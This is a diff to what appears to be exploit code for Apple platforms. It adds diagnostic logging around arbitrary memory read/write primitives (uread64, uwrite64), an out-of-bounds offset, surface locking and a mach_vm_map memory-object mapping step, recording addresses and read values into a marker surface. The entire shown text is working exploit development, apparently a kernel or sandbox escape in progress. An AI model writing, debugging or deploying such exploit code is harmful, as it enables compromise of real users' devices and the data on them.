@@ -1433,6 +1433,9 @@
         }
         uwrite64(_marker_surface + 0x3F08n, 0x4d4c4b0000000000n + (s << 40n)); // "MLK<s>\0\0"
         surface_mlock(search_mapping_address, search_mapping_size);
+        // DIAG: verify search_mapping is still readable after MO creation
+        let sm_diag = uread64(search_mapping_address);
+        uwrite64(_marker_surface + 0x3F40n, sm_diag); // search_mapping[0] value
         uwrite64(_marker_surface + 0x3F08n, 0x53434e0000000000n + (s << 40n)); // "SCN<s>\0\0"
         uwrite64(_marker_surface + 0x3F10n, 0x534d4d3100000000n); // "SMM1" — before mach_vm_map
         // 4. Map MO at a fresh address (avoid overwriting pc_address)
@@ -1446,9 +1449,13 @@
           continue;
         }
         uwrite64(_marker_surface + 0x3F28n, 0x4d41503200000000n); // "MAP2"
+        // DIAG: store mo_read_addr for debugging
+        uwrite64(_marker_surface + 0x3F50n, mo_read_addr);
         // 5. Read MO page — check if it has non-marker data
         uwrite64(_marker_surface + 0x3F10n, 0x4447303100000000n); // "DG01" — before uread64
-        let diag_first_val = uread64(mo_read_addr + oob_offset);
+        let read_target = mo_read_addr + oob_offset;
+        uwrite64(_marker_surface + 0x3F48n, read_target); // store the address being read
+        let diag_first_val = uread64(read_target);
         uwrite64(_marker_surface + 0x3F10n, 0x4447303200000000n + diag_first_val); // "DG02"+val
         uwrite64(_marker_surface + 0x3F48n, diag_first_val);
         uwrite64(_marker_surface + 0x3F10n, 0x4447303300000000n); // "DG03" — after write to 0x3F48
